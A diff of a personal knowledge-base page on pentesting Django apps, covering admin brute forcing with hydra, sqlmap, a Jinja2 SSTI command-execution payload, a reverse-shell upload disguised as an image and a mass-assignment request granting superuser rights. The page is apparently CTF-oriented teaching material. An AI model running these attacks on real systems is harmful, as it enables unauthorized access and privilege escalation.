@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:21 -->
+<!-- 2026-08-07 Fri 15:45 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Django Django</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,24 +868,24 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org7a22b02">Components</a></li>
-<li><a href="#org2933935">Architecture</a></li>
-<li><a href="#org4773156">Attack Surface</a>
+<li><a href="#org7ed4e19">Components</a></li>
+<li><a href="#orgb64b225">Architecture</a></li>
+<li><a href="#org4f76a56">Attack Surface</a>
 <ul>
-<li><a href="#orgfa4999f">Django Admin — Default Exposed Interface</a></li>
-<li><a href="#org0cedc86">SQL Injection — Raw Queries</a></li>
-<li><a href="#org1d20171">Server-Side Template Injection (SSTI)</a></li>
-<li><a href="#org79b4287">CSRF</a></li>
-<li><a href="#org0821a98">XSS — Template Auto-escaping Disabled</a></li>
-<li><a href="#org89de1b2">Debug Mode — Information Disclosure</a></li>
-<li><a href="#orgbd120a2">Insecure Direct Object References</a></li>
-<li><a href="#org7bb5835">Django REST Framework — Browsable API</a></li>
-<li><a href="#org34c489e">File Upload</a></li>
-<li><a href="#orgf736c65">Mass Assignment via RF Serialisers</a></li>
+<li><a href="#org34b261e">Django Admin — Default Exposed Interface</a></li>
+<li><a href="#orgf5c3b46">SQL Injection — Raw Queries</a></li>
+<li><a href="#org78152fe">Server-Side Template Injection (SSTI)</a></li>
+<li><a href="#org38c86ac">CSRF</a></li>
+<li><a href="#orga19fdbd">XSS — Template Auto-escaping Disabled</a></li>
+<li><a href="#orga348e38">Debug Mode — Information Disclosure</a></li>
+<li><a href="#org76d2397">Insecure Direct Object References</a></li>
+<li><a href="#orgd09a98c">Django REST Framework — Browsable API</a></li>
+<li><a href="#org011de33">File Upload</a></li>
+<li><a href="#org53f5760">Mass Assignment via RF Serialisers</a></li>
 </ul>
 </li>
-<li><a href="#org81df50b">Enumeration Tips</a></li>
-<li><a href="#org4d44c9f">Tips</a></li>
+<li><a href="#org6d55f02">Enumeration Tips</a></li>
+<li><a href="#org3573ce8">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -927,9 +909,9 @@ Related: <a href="20260611T064753--web-application-testing-methodology__cybersec
          <a href="20260207T065314--cross-site-scripting__cybersecurity_technique.html">XSS</a>
          <a href="20260213T071848==csrf--cross-site-request-forgery__cybersecurity_technique.html">CSRF</a>
 </p>
-<div id="outline-container-org7a22b02" class="outline-2">
-<h2 id="org7a22b02">Components</h2>
-<div class="outline-text-2" id="text-org7a22b02">
+<div id="outline-container-org7ed4e19" class="outline-2">
+<h2 id="org7ed4e19">Components</h2>
+<div class="outline-text-2" id="text-org7ed4e19">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -987,10 +969,10 @@ Related: <a href="20260611T064753--web-application-testing-methodology__cybersec
 </table>
 </div>
 </div>
-<div id="outline-container-org2933935" class="outline-2">
-<h2 id="org2933935">Architecture</h2>
-<div class="outline-text-2" id="text-org2933935">
-<pre class="example" id="orgcfb8fc9">
+<div id="outline-container-orgb64b225" class="outline-2">
+<h2 id="orgb64b225">Architecture</h2>
+<div class="outline-text-2" id="text-orgb64b225">
+<pre class="example" id="org1252d86">
 Browser → Nginx → Gunicorn → Django (urls.py → views.py → models.py) → Database
 </pre>
 
@@ -1002,13 +984,13 @@ Templates handle HTML rendering server-side. DDjango REST Framework
 </p>
 </div>
 </div>
-<div id="outline-container-org4773156" class="outline-2">
-<h2 id="org4773156">Attack Surface</h2>
-<div class="outline-text-2" id="text-org4773156">
+<div id="outline-container-org4f76a56" class="outline-2">
+<h2 id="org4f76a56">Attack Surface</h2>
+<div class="outline-text-2" id="text-org4f76a56">
 </div>
-<div id="outline-container-orgfa4999f" class="outline-3">
-<h3 id="orgfa4999f">Django Admin — Default Exposed Interface</h3>
-<div class="outline-text-3" id="text-orgfa4999f">
+<div id="outline-container-org34b261e" class="outline-3">
+<h3 id="org34b261e">Django Admin — Default Exposed Interface</h3>
+<div class="outline-text-3" id="text-org34b261e">
 <p>
 Django ships with a powerful admin interface at <code>/admin/</code> by
 default. It is frequently left enabled in production with weak
@@ -1016,11 +998,11 @@ or default credentials.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_99c12c5f810c422d87f8998d645733e3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_89b6851d19aa447fac19f53651752cc4>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_99c12c5f810c422d87f8998d645733e3=document.querySelector('button[name=btn_99c12c5f810c422d87f8998d645733e3]');
-copyBtnbtn_99c12c5f810c422d87f8998d645733e3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl http://$IP/admin/\n`);copyBtnbtn_99c12c5f810c422d87f8998d645733e3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_99c12c5f810c422d87f8998d645733e3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_89b6851d19aa447fac19f53651752cc4=document.querySelector('button[name=btn_89b6851d19aa447fac19f53651752cc4]');
+copyBtnbtn_89b6851d19aa447fac19f53651752cc4.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl http://$IP/admin/\n`);copyBtnbtn_89b6851d19aa447fac19f53651752cc4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_89b6851d19aa447fac19f53651752cc4.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1034,11 +1016,11 @@ lockout is not enabled by default:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_54c5baf417514dc8a170881e7508e402>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2458db0469d34f8faef3afc5a078e6f0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_54c5baf417514dc8a170881e7508e402=document.querySelector('button[name=btn_54c5baf417514dc8a170881e7508e402]');
-copyBtnbtn_54c5baf417514dc8a170881e7508e402.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`hydra -l admin -P /usr/share/wordlists/rockyou.txt \\\n  http-post-form \\\n  \"$IP/admin/login/:username=^USER^&password=^PASS^&csrfmiddlewaretoken=<token>:Please enter the correct\"\n`);copyBtnbtn_54c5baf417514dc8a170881e7508e402.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_54c5baf417514dc8a170881e7508e402.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_2458db0469d34f8faef3afc5a078e6f0=document.querySelector('button[name=btn_2458db0469d34f8faef3afc5a078e6f0]');
+copyBtnbtn_2458db0469d34f8faef3afc5a078e6f0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`hydra -l admin -P /usr/share/wordlists/rockyou.txt \\\n  http-post-form \\\n  \"$IP/admin/login/:username=^USER^&password=^PASS^&csrfmiddlewaretoken=<token>:Please enter the correct\"\n`);copyBtnbtn_2458db0469d34f8faef3afc5a078e6f0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2458db0469d34f8faef3afc5a078e6f0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1054,15 +1036,15 @@ from the login page first and include it in the Hydra form string.
 </p>
 </div>
 </div>
-<div id="outline-container-org0cedc86" class="outline-3">
-<h3 id="org0cedc86">SQL Injection — Raw Queries</h3>
-<div class="outline-text-3" id="text-org0cedc86">
+<div id="outline-container-orgf5c3b46" class="outline-3">
+<h3 id="orgf5c3b46">SQL Injection — Raw Queries</h3>
+<div class="outline-text-3" id="text-orgf5c3b46">
 <p>
 Django's ORM parameterises queries by default, making standard
 SQLi difficult. However, raw queries bypass this protection:
 </p>
 
-<pre class="example" id="org41c9698">
+<pre class="example" id="org4adbb83">
 # Vulnerable
 User.objects.raw(f"SELECT * FROM users WHERE name = '{name}'")
 
@@ -1076,11 +1058,11 @@ in performance-sensitive code paths:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_3204397e4a934adc9ddf33e47c0b3709>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1173591458d04b45bb900dfb53a3cfad>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_3204397e4a934adc9ddf33e47c0b3709=document.querySelector('button[name=btn_3204397e4a934adc9ddf33e47c0b3709]');
-copyBtnbtn_3204397e4a934adc9ddf33e47c0b3709.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`sqlmap -u \"http://$IP/search/?q=test\" --dbs\n`);copyBtnbtn_3204397e4a934adc9ddf33e47c0b3709.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3204397e4a934adc9ddf33e47c0b3709.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_1173591458d04b45bb900dfb53a3cfad=document.querySelector('button[name=btn_1173591458d04b45bb900dfb53a3cfad]');
+copyBtnbtn_1173591458d04b45bb900dfb53a3cfad.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`sqlmap -u \"http://$IP/search/?q=test\" --dbs\n`);copyBtnbtn_1173591458d04b45bb900dfb53a3cfad.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1173591458d04b45bb900dfb53a3cfad.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1089,9 +1071,9 @@ let res = copyTextToClipboard(`sqlmap -u \"http://$IP/search/?q=test\" --dbs\n`)
 </div></div>
 </div>
 </div>
-<div id="outline-container-org1d20171" class="outline-3">
-<h3 id="org1d20171">Server-Side Template Injection (SSTI)</h3>
-<div class="outline-text-3" id="text-org1d20171">
+<div id="outline-container-org78152fe" class="outline-3">
+<h3 id="org78152fe">Server-Side Template Injection (SSTI)</h3>
+<div class="outline-text-3" id="text-org78152fe">
 <p>
 Django uses its own template engine which is sandboxed and
 generally safe. However, applications sometimes use Jinja2
@@ -1099,11 +1081,11 @@ instead, which is exploitable.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a2b6c0ed3c334e06b5fef19ea4a5752b>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_6df2ce97cba9464c852fc3cb7084b035>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a2b6c0ed3c334e06b5fef19ea4a5752b=document.querySelector('button[name=btn_a2b6c0ed3c334e06b5fef19ea4a5752b]');
-copyBtnbtn_a2b6c0ed3c334e06b5fef19ea4a5752b.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Test for SSTI\ncurl \"http://$IP/page/?name={{7*7}}\"\n`);copyBtnbtn_a2b6c0ed3c334e06b5fef19ea4a5752b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a2b6c0ed3c334e06b5fef19ea4a5752b.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_6df2ce97cba9464c852fc3cb7084b035=document.querySelector('button[name=btn_6df2ce97cba9464c852fc3cb7084b035]');
+copyBtnbtn_6df2ce97cba9464c852fc3cb7084b035.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Test for SSTI\ncurl \"http://$IP/page/?name={{7*7}}\"\n`);copyBtnbtn_6df2ce97cba9464c852fc3cb7084b035.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6df2ce97cba9464c852fc3cb7084b035.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1117,14 +1099,14 @@ If the response contains <code>49</code>, SSTI is confirmed. Jinja2 SSTI
 can lead to RCE via Python object traversal:
 </p>
 
-<pre class="example" id="org0ae8b5d">
+<pre class="example" id="org0b2f955">
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 </pre>
 </div>
 </div>
-<div id="outline-container-org79b4287" class="outline-3">
-<h3 id="org79b4287">CSRF</h3>
-<div class="outline-text-3" id="text-org79b4287">
+<div id="outline-container-org38c86ac" class="outline-3">
+<h3 id="org38c86ac">CSRF</h3>
+<div class="outline-text-3" id="text-org38c86ac">
 <p>
 Django includes CSRF protection by default via a middleware and
 template tag. Common bypasses:
@@ -1143,15 +1125,15 @@ the request succeeds. See <a href="20260213T071848==csrf--cross-site-request-for
 </p>
 </div>
 </div>
-<div id="outline-container-org0821a98" class="outline-3">
-<h3 id="org0821a98">XSS — Template Auto-escaping Disabled</h3>
-<div class="outline-text-3" id="text-org0821a98">
+<div id="outline-container-orga19fdbd" class="outline-3">
+<h3 id="orga19fdbd">XSS — Template Auto-escaping Disabled</h3>
+<div class="outline-text-3" id="text-orga19fdbd">
 <p>
 Django templates auto-escape output by default. Escaping can
 be disabled with the <code>safe</code> filter or <code>{% autoescape off %}</code>:
 </p>
 
-<pre class="example" id="orgada5f48">
+<pre class="example" id="org2abde3b">
 {{ user_input|safe }}
 {% autoescape off %}{{ user_input }}{% endautoescape %}
 </pre>
@@ -1163,9 +1145,9 @@ See <a href="20260207T065314--cross-site-scripting__cybersecurity_technique.html
 </p>
 </div>
 </div>
-<div id="outline-container-org89de1b2" class="outline-3">
-<h3 id="org89de1b2">Debug Mode — Information Disclosure</h3>
-<div class="outline-text-3" id="text-org89de1b2">
+<div id="outline-container-orga348e38" class="outline-3">
+<h3 id="orga348e38">Debug Mode — Information Disclosure</h3>
+<div class="outline-text-3" id="text-orga348e38">
 <p>
 Django's debug mode exposes detailed error pages including full
 stack traces, local variables, settings values, and installed
@@ -1176,11 +1158,11 @@ apps. It should never be enabled in production.
 Trigger an error to check:
 </p>
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e8dc568e70614efe85df9f7991aa6bea>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8f23b378685248beb82c6fb3bc11563f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_e8dc568e70614efe85df9f7991aa6bea=document.querySelector('button[name=btn_e8dc568e70614efe85df9f7991aa6bea]');
-copyBtnbtn_e8dc568e70614efe85df9f7991aa6bea.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl \"http://$IP/nonexistent-path-that-causes-404\"\ncurl \"http://$IP/?id='\"\n`);copyBtnbtn_e8dc568e70614efe85df9f7991aa6bea.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e8dc568e70614efe85df9f7991aa6bea.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_8f23b378685248beb82c6fb3bc11563f=document.querySelector('button[name=btn_8f23b378685248beb82c6fb3bc11563f]');
+copyBtnbtn_8f23b378685248beb82c6fb3bc11563f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl \"http://$IP/nonexistent-path-that-causes-404\"\ncurl \"http://$IP/?id='\"\n`);copyBtnbtn_8f23b378685248beb82c6fb3bc11563f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8f23b378685248beb82c6fb3bc11563f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1200,13 +1182,13 @@ A Django debug error page reveals:
 </ul>
 </div>
 </div>
-<div id="outline-container-orgbd120a2" class="outline-3">
-<h3 id="orgbd120a2">Insecure Direct Object References</h3>
-<div class="outline-text-3" id="text-orgbd120a2">
+<div id="outline-container-org76d2397" class="outline-3">
+<h3 id="org76d2397">Insecure Direct Object References</h3>
+<div class="outline-text-3" id="text-org76d2397">
 <p>
 Django views commonly use integer primary keys in URLs:
 </p>
-<pre class="example" id="orge6108e8">
+<pre class="example" id="org8699476">
 /api/users/1/
 /api/orders/42/
 </pre>
@@ -1217,9 +1199,9 @@ per endpoint. See <a href="20260207T065343==idor--insecure-direct-object-referen
 </p>
 </div>
 </div>
-<div id="outline-container-org7bb5835" class="outline-3">
-<h3 id="org7bb5835">Django REST Framework — Browsable API</h3>
-<div class="outline-text-3" id="text-org7bb5835">
+<div id="outline-container-orgd09a98c" class="outline-3">
+<h3 id="orgd09a98c">Django REST Framework — Browsable API</h3>
+<div class="outline-text-3" id="text-orgd09a98c">
 <p>
 DRF includes a browsable HTML API interface enabled by default.
 It may expose endpoints and their accepted parameters without
@@ -1227,11 +1209,11 @@ authentication:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_39d736dbf87e4486826a440549c53513>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_03495a3850df442a9e612b4673452b43>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_39d736dbf87e4486826a440549c53513=document.querySelector('button[name=btn_39d736dbf87e4486826a440549c53513]');
-copyBtnbtn_39d736dbf87e4486826a440549c53513.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl -H \"Accept: text/html\" http://$IP/api/\n`);copyBtnbtn_39d736dbf87e4486826a440549c53513.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_39d736dbf87e4486826a440549c53513.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_03495a3850df442a9e612b4673452b43=document.querySelector('button[name=btn_03495a3850df442a9e612b4673452b43]');
+copyBtnbtn_03495a3850df442a9e612b4673452b43.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl -H \"Accept: text/html\" http://$IP/api/\n`);copyBtnbtn_03495a3850df442a9e612b4673452b43.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_03495a3850df442a9e612b4673452b43.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1244,7 +1226,7 @@ Also check DRF permission classes — <code>AllowAny</code> on sensitive
 endpoints is a common misconfiguration:
 </p>
 
-<pre class="example" id="org1b57754">
+<pre class="example" id="org260e60e">
 # Overly permissive
 permission_classes = [AllowAny]
 
@@ -1253,9 +1235,9 @@ permission_classes = [IsAuthenticated]
 </pre>
 </div>
 </div>
-<div id="outline-container-org34c489e" class="outline-3">
-<h3 id="org34c489e">File Upload</h3>
-<div class="outline-text-3" id="text-org34c489e">
+<div id="outline-container-org011de33" class="outline-3">
+<h3 id="org011de33">File Upload</h3>
+<div class="outline-text-3" id="text-org011de33">
 <p>
 Django handles file uploads via <code>FileField</code> and <code>ImageField</code>.
 Common issues:
@@ -1269,11 +1251,11 @@ accessible via browser</li>
 </ul>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_90043e43d02c4aabafd8442974c610ff>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ff033955b6a94e21b71ff33facefbd6d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_90043e43d02c4aabafd8442974c610ff=document.querySelector('button[name=btn_90043e43d02c4aabafd8442974c610ff]');
-copyBtnbtn_90043e43d02c4aabafd8442974c610ff.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Try uploading a Python reverse shell disguised as an image\ncurl -X POST http://$IP/upload/ \\\n  -F \"file=@shell.py;type=image/jpeg\"\n`);copyBtnbtn_90043e43d02c4aabafd8442974c610ff.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_90043e43d02c4aabafd8442974c610ff.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ff033955b6a94e21b71ff33facefbd6d=document.querySelector('button[name=btn_ff033955b6a94e21b71ff33facefbd6d]');
+copyBtnbtn_ff033955b6a94e21b71ff33facefbd6d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Try uploading a Python reverse shell disguised as an image\ncurl -X POST http://$IP/upload/ \\\n  -F \"file=@shell.py;type=image/jpeg\"\n`);copyBtnbtn_ff033955b6a94e21b71ff33facefbd6d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ff033955b6a94e21b71ff33facefbd6d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1284,20 +1266,20 @@ let res = copyTextToClipboard(`# Try uploading a Python reverse shell disguised 
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf736c65" class="outline-3">
-<h3 id="orgf736c65">Mass Assignment via RF Serialisers</h3>
-<div class="outline-text-3" id="text-orgf736c65">
+<div id="outline-container-org53f5760" class="outline-3">
+<h3 id="org53f5760">Mass Assignment via RF Serialisers</h3>
+<div class="outline-text-3" id="text-org53f5760">
 <p>
 DRF serialisers can expose writable fields that should be
 read-only. Test by sending extra fields in POST/PUT requests:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_4dd5a0a0730e421f9d9750e46adc53f6>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ea5147d665b94460994a77f05fbad67d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_4dd5a0a0730e421f9d9750e46adc53f6=document.querySelector('button[name=btn_4dd5a0a0730e421f9d9750e46adc53f6]');
-copyBtnbtn_4dd5a0a0730e421f9d9750e46adc53f6.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl -X PATCH http://$IP/api/users/1/ \\\n  -H \"Content-Type: application/json\" \\\n  -H \"Authorization: Bearer $TOKEN\" \\\n  -d '{\"is_staff\":true,\"is_superuser\":true}'\n`);copyBtnbtn_4dd5a0a0730e421f9d9750e46adc53f6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_4dd5a0a0730e421f9d9750e46adc53f6.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ea5147d665b94460994a77f05fbad67d=document.querySelector('button[name=btn_ea5147d665b94460994a77f05fbad67d]');
+copyBtnbtn_ea5147d665b94460994a77f05fbad67d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl -X PATCH http://$IP/api/users/1/ \\\n  -H \"Content-Type: application/json\" \\\n  -H \"Authorization: Bearer $TOKEN\" \\\n  -d '{\"is_staff\":true,\"is_superuser\":true}'\n`);copyBtnbtn_ea5147d665b94460994a77f05fbad67d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ea5147d665b94460994a77f05fbad67d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1310,9 +1292,9 @@ let res = copyTextToClipboard(`curl -X PATCH http://$IP/api/users/1/ \\\n  -H \"
 </div>
 </div>
 </div>
-<div id="outline-container-org81df50b" class="outline-2">
-<h2 id="org81df50b">Enumeration Tips</h2>
-<div class="outline-text-2" id="text-org81df50b">
+<div id="outline-container-org6d55f02" class="outline-2">
+<h2 id="org6d55f02">Enumeration Tips</h2>
+<div class="outline-text-2" id="text-org6d55f02">
 <ul class="org-ul">
 <li>Always check <code>/admin/</code> — it is present by default</li>
 <li>Check <code>/api/</code> and <code>/api/v1/</code> for DRF endpoints</li>
@@ -1327,9 +1309,9 @@ populate these automatically</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org4d44c9f" class="outline-2">
-<h2 id="org4d44c9f">Tips</h2>
-<div class="outline-text-2" id="text-org4d44c9f">
+<div id="outline-container-org3573ce8" class="outline-2">
+<h2 id="org3573ce8">Tips</h2>
+<div class="outline-text-2" id="text-org3573ce8">
 <ul class="org-ul">
 <li>Debug mode is the highest-value finding in a Django app —
 always try to trigger error pages</li>
@@ -1347,20 +1329,6 @@ configured — common in CTFs</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1368,7 +1336,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
